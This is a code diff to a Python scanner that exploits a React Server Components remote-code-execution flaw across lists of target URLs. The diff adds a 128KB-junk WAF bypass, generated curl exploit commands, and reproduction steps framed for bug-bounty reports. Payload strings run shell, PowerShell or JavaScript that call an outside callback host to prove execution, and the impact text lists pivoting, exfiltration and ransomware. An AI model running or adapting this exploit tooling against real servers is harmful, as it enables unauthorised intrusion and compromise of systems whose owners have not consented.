@@ -684,6 +684,8 @@ class PayloadTester:
             - callback_sent: whether callback was sent
             - response_evidence: evidence from response
             - all_attempts: list of all test results
+            - request_details: full request details for reproduction
+            - curl_command: ready-to-use curl command
         """
         result = {
             'rce_confirmed': False,
@@ -693,7 +695,10 @@ class PayloadTester:
             'callback_url': self.callback_url,
             'response_evidence': None,
             'all_attempts': [],
-            'waf_bypass_used': False
+            'waf_bypass_used': False,
+            'request_details': None,
+            'curl_command': None,
+            'reproduction_steps': None
         }
 
         # Determine target endpoints
@@ -780,13 +785,36 @@ class PayloadTester:
                         result['successful_endpoint'] = endpoint
                         result['all_attempts'].append(attempt)
 
+                        # Capture full request details for reproduction
+                        result['request_details'] = {
+                            'method': 'POST',
+                            'url': test_url,
+                            'headers': req_headers,
+                            'body': payload_data['body'],
+                            'content_type': payload_data.get('content_type'),
+                            'response_status': response.status_code,
+                            'response_headers': dict(response.headers),
+                        }
+
+                        # Generate curl command for reproduction
+                        result['curl_command'] = self._generate_curl_command(
+                            test_url, req_headers, payload_data['body']
+                        )
+
+                        # Generate reproduction steps
+                        result['reproduction_steps'] = self._generate_reproduction_steps(
+                            test_url, req_headers, payload_data, payload_name,
+                            response, rce_check, self.callback_url
+                        )
+
                         # Track success
                         with self._lock:
                             self.rce_confirmed_count += 1
                             self.successful_payloads[parsed.netloc] = {
                                 'payload': payload_name,
                                 'endpoint': endpoint,
-                                'evidence': rce_check
+                                'evidence': rce_check,
+                                'curl_command': result['curl_command']
                             }
 
                         return result
@@ -818,13 +846,38 @@ class PayloadTester:
                             result['successful_endpoint'] = endpoint
                             result['all_attempts'].append(attempt)
 
+                            # Capture full request details for reproduction (with WAF bypass)
+                            result['request_details'] = {
+                                'method': 'POST',
+                                'url': test_url,
+                                'headers': req_headers,
+                                'body': bypass_payload['body'],
+                                'content_type': bypass_payload.get('content_type'),
+                                'response_status': bypass_response.status_code,
+                                'response_headers': dict(bypass_response.headers),
+                                'waf_bypass': True,
+                                'junk_size_bytes': bypass_payload.get('junk_size', self.waf_junk_size),
+                            }
+
+                            # Generate curl command for reproduction
+                            result['curl_command'] = self._generate_curl_command(
+                                test_url, req_headers, bypass_payload['body'], waf_bypass=True
+                            )
+
+                            # Generate reproduction steps
+                            result['reproduction_steps'] = self._generate_reproduction_steps(
+                                test_url, req_headers, bypass_payload, f"{payload_name}_waf_bypass",
+                                bypass_response, bypass_check, self.callback_url, waf_bypass=True
+                            )
+
                             with self._lock:
                                 self.rce_confirmed_count += 1
                                 self.successful_payloads[parsed.netloc] = {
                                     'payload': f"{payload_name}_waf_bypass",
                                     'endpoint': endpoint,
                                     'evidence': bypass_check,
-                                    'waf_bypass': True
+                                    'waf_bypass': True,
+                                    'curl_command': result['curl_command']
                                 }
 
                             return result
@@ -846,6 +899,207 @@ class PayloadTester:
                 'os_fingerprints': len(self.os_fingerprints),
                 'successful_payloads': dict(self.successful_payloads)
             }
+
+    def _generate_curl_command(self, url, headers, body, waf_bypass=False):
+        """Generate a curl command for reproducing the request"""
+        # Escape single quotes in body for shell
+        escaped_body = body.replace("'", "'\\''")
+
+        # Build header arguments
+        header_args = []
+        for key, value in headers.items():
+            header_args.append(f"-H '{key}: {value}'")
+
+        headers_str = ' '.join(header_args)
+
+        # For WAF bypass, note that body contains junk prefix
+        if waf_bypass:
+            comment = "# NOTE: Body contains 128KB junk data prefix for WAF bypass\n"
+        else:
+            comment = ""
+
+        curl_cmd = f"""{comment}curl -X POST '{url}' \\
+  {headers_str} \\
+  --data-raw $'{escaped_body}'"""
+
+        return curl_cmd
+
+    def _generate_reproduction_steps(self, url, headers, payload_data, payload_name,
+                                      response, rce_check, callback_url, waf_bypass=False):
+        """Generate step-by-step reproduction instructions for bug bounty analysts"""
+
+        verification_method = rce_check.get('method', 'unknown')
+        evidence = rce_check.get('evidence', 'N/A')
+
+        # Determine what the payload does
+        if 'unix_shell' in payload_name:
+            payload_desc = 'Unix shell command execution via sh -c'
+            payload_command = 'sh -c "result=$((41*271)); curl -s <CALLBACK>?r=$result"'
+            expected_calc = '41 * 271 = 11111'
+        elif 'windows_powershell' in payload_name:
+            payload_desc = 'Windows PowerShell command execution'
+            payload_command = 'powershell -c "$r=41*271; Invoke-WebRequest -Uri \'<CALLBACK>?r=$r\'"'
+            expected_calc = '41 * 271 = 11111'
+        elif 'lachlan_simple' in payload_name:
+            payload_desc = 'React Flight protocol exploitation via Function constructor gadget'
+            payload_command = 'JavaScript: fetch("<CALLBACK>?poc=lachlan_simple&r=" + (41*271))'
+            expected_calc = '41 * 271 = 11111'
+        elif 'webpack' in payload_name:
+            payload_desc = 'Webpack-specific gadget chain exploitation'
+            payload_command = 'JavaScript: fetch("<CALLBACK>?poc=webpack&r=" + (41*271))'
+            expected_calc = '41 * 271 = 11111'
+        else:
+            payload_desc = 'RCE payload'
+            payload_command = 'Custom payload'
+            expected_calc = '41 * 271 = 11111'
+
+        steps = f"""
+================================================================================
+REPRODUCTION STEPS FOR BUG BOUNTY ANALYST
+================================================================================
+
+VULNERABILITY: CVE-2025-55182 - React Server Components Remote Code Execution
+TARGET URL: {url}
+PAYLOAD TYPE: {payload_name}
+VERIFIED: {verification_method}
+
+--------------------------------------------------------------------------------
+STEP 1: UNDERSTAND THE VULNERABILITY
+--------------------------------------------------------------------------------
+This vulnerability exploits unsafe deserialization in React Server Components
+(RSC). The server processes the "1_$ACTION_ID" field in multipart form data
+without proper sanitization, allowing arbitrary code execution.
+
+Affected: React 19.0.0, 19.1.0, 19.1.1, 19.2.0 (and frameworks using RSC)
+CVSSv3: 10.0 CRITICAL
+
+--------------------------------------------------------------------------------
+STEP 2: SET UP CALLBACK VERIFICATION (RECOMMENDED)
+--------------------------------------------------------------------------------
+1. Go to https://webhook.site and create a new webhook
+2. Copy your unique URL (e.g., https://webhook.site/abc-123-def)
+3. This will receive the callback when the payload executes
+
+--------------------------------------------------------------------------------
+STEP 3: PREPARE THE REQUEST
+--------------------------------------------------------------------------------
+The exploit sends a POST request with these key elements:
+
+TARGET ENDPOINT: {url}
+
+REQUIRED HEADERS:
+  Content-Type: {headers.get('Content-Type', 'multipart/form-data')}
+  Next-Action: x
+  Accept: */*
+
+PAYLOAD MECHANISM:
+  {payload_desc}
+
+PAYLOAD COMMAND:
+  {payload_command}
+
+EXPECTED CALCULATION:
+  {expected_calc}
+
+--------------------------------------------------------------------------------
+STEP 4: EXECUTE THE TEST
+--------------------------------------------------------------------------------
+"""
+
+        if waf_bypass:
+            steps += f"""
+NOTE: WAF bypass required - prepend 128KB of random characters to the body.
+
+Option A: Use the scanner tool:
+  python3 react_scanner_proxy.py -f target.txt --callback "YOUR_WEBHOOK_URL"
+
+Option B: Use the provided curl command (includes WAF bypass junk):
+"""
+        else:
+            steps += """
+Option A: Use the scanner tool:
+  python3 react_scanner_proxy.py -f target.txt --callback "YOUR_WEBHOOK_URL"
+
+Option B: Use curl directly:
+"""
+
+        steps += f"""
+{self._generate_curl_command(url, headers, payload_data['body'], waf_bypass)}
+
+--------------------------------------------------------------------------------
+STEP 5: VERIFY EXPLOITATION
+--------------------------------------------------------------------------------
+Verification method used: {verification_method.upper()}
+Evidence: {evidence}
+
+CHECK FOR THESE INDICATORS:
+
+1. X-Action-Redirect Header:
+   Look for: X-Action-Redirect: /login?a=11111
+   The "11111" is the result of 41*271, proving code execution.
+
+2. Response Body:
+   Search for "11111" in the response (not echoed from request).
+
+3. Callback Verification (MOST DEFINITIVE):
+   Check your webhook.site for incoming request:
+   - URL will contain: ?r=11111
+   - This proves the server executed: $((41*271)) = 11111
+
+--------------------------------------------------------------------------------
+STEP 6: DOCUMENT EVIDENCE
+--------------------------------------------------------------------------------
+For your bug bounty report, capture:
+
+1. Screenshot of the HTTP request/response
+2. Screenshot of webhook.site showing the callback
+3. The curl command used (provided above)
+4. Response headers showing X-Action-Redirect (if present)
+
+--------------------------------------------------------------------------------
+RESPONSE RECEIVED
+--------------------------------------------------------------------------------
+HTTP Status: {response.status_code}
+Relevant Headers:
+"""
+        # Add relevant response headers
+        for header in ['X-Action-Redirect', 'Content-Type', 'Server', 'X-Powered-By']:
+            if header in response.headers:
+                steps += f"  {header}: {response.headers[header]}\n"
+
+        steps += f"""
+--------------------------------------------------------------------------------
+IMPACT STATEMENT
+--------------------------------------------------------------------------------
+This vulnerability allows unauthenticated remote code execution on the server.
+An attacker can:
+- Execute arbitrary system commands
+- Read/write files on the server
+- Pivot to internal networks
+- Exfiltrate sensitive data
+- Deploy malware or ransomware
+
+CVSS 3.1 Score: 10.0 (CRITICAL)
+- Attack Vector: Network
+- Attack Complexity: Low
+- Privileges Required: None
+- User Interaction: None
+- Scope: Changed
+- Confidentiality: High
+- Integrity: High
+- Availability: High
+
+--------------------------------------------------------------------------------
+REMEDIATION
+--------------------------------------------------------------------------------
+1. Upgrade React to patched version (19.0.1+, 19.1.2+, or 19.2.1+)
+2. Upgrade Next.js to patched version (15.0.5+, 15.1.9+, etc.)
+3. Implement WAF rules to block malicious RSC payloads
+4. Add input validation for server action parameters
+
+================================================================================
+"""
+        return steps
 
 
 def mask_credentials(url):
@@ -3424,22 +3678,66 @@ class ReactScanner:
                 if rce_result.get('callback_url'):
                     result['score_factors'].append(f'Callback URL: {rce_result["callback_url"]}')
 
-                # Print RCE confirmation banner
-                print(f"\n{'='*60}")
-                print(f"[\033[91mRCE CONFIRMED\033[0m] {url}")
-                print(f"{'='*60}")
+                # Print RCE confirmation banner with full details
+                print(f"\n{'='*80}")
+                print(f"[\033[91m!!! RCE CONFIRMED !!!\033[0m] {url}")
+                print(f"{'='*80}")
+                print(f"\n  TARGET DETAILS:")
+                print(f"  ---------------")
+                print(f"  URL: {url}")
                 print(f"  Payload: {payload}")
                 print(f"  Endpoint: {endpoint}")
-                print(f"  OS: {os_info}")
-                print(f"  Verification: {evidence}")
+                print(f"  OS Detected: {os_info}")
+                print(f"  Verification Method: {evidence}")
                 if rce_result.get('waf_bypass_used'):
-                    print(f"  WAF Bypass: Used (junk data prepend)")
+                    print(f"  WAF Bypass: \033[93mUsed (128KB junk data prepend)\033[0m")
+
+                # Print request details
+                req_details = rce_result.get('request_details', {})
+                if req_details:
+                    print(f"\n  REQUEST DETAILS:")
+                    print(f"  ----------------")
+                    print(f"  Method: {req_details.get('method', 'POST')}")
+                    print(f"  Full URL: {req_details.get('url', url + endpoint)}")
+                    print(f"  Content-Type: {req_details.get('content_type', 'multipart/form-data')}")
+                    print(f"\n  Headers Sent:")
+                    for hdr, val in req_details.get('headers', {}).items():
+                        print(f"    {hdr}: {val}")
+                    print(f"\n  Response Status: {req_details.get('response_status', 'N/A')}")
+
+                # Print callback info
                 if rce_result.get('callback_url'):
-                    print(f"  Callback: {rce_result['callback_url']}")
-                    print(f"  [!] Check callback URL for definitive proof")
-                print(f"{'='*60}")
+                    print(f"\n  CALLBACK VERIFICATION:")
+                    print(f"  ----------------------")
+                    print(f"  Callback URL: {rce_result['callback_url']}")
+                    print(f"  \033[93m[!] CHECK YOUR WEBHOOK FOR REQUEST WITH ?r=11111\033[0m")
+
+                # Print curl command
+                curl_cmd = rce_result.get('curl_command')
+                if curl_cmd:
+                    print(f"\n  CURL COMMAND (for reproduction):")
+                    print(f"  ---------------------------------")
+                    # Truncate if too long (WAF bypass payloads are huge)
+                    if len(curl_cmd) > 500:
+                        print(f"  [Payload truncated - full command in results JSON]")
+                        print(f"  curl -X POST '{req_details.get('url', url)}' \\")
+                        print(f"    -H 'Content-Type: {req_details.get('content_type', 'multipart/form-data')}' \\")
+                        print(f"    -H 'Next-Action: x' \\")
+                        print(f"    --data-raw '<PAYLOAD_BODY>'")
+                    else:
+                        for line in curl_cmd.split('\n'):
+                            print(f"  {line}")
+
+                print(f"\n{'='*80}")
                 print(f"[\033[92mSCANNING STOPPED\033[0m] - Target confirmed vulnerable")
-                print(f"{'='*60}\n")
+                print(f"{'='*80}")
+                print(f"\n\033[93m[!] Full reproduction steps saved to results JSON\033[0m")
+                print(f"\033[93m[!] See 'reproduction_steps' field for bug bounty report\033[0m\n")
+
+                # Store reproduction steps in result
+                result['reproduction_steps'] = rce_result.get('reproduction_steps')
+                result['curl_command'] = rce_result.get('curl_command')
+                result['request_details'] = rce_result.get('request_details')
 
                 # STOP SCANNING - return immediately
                 return result
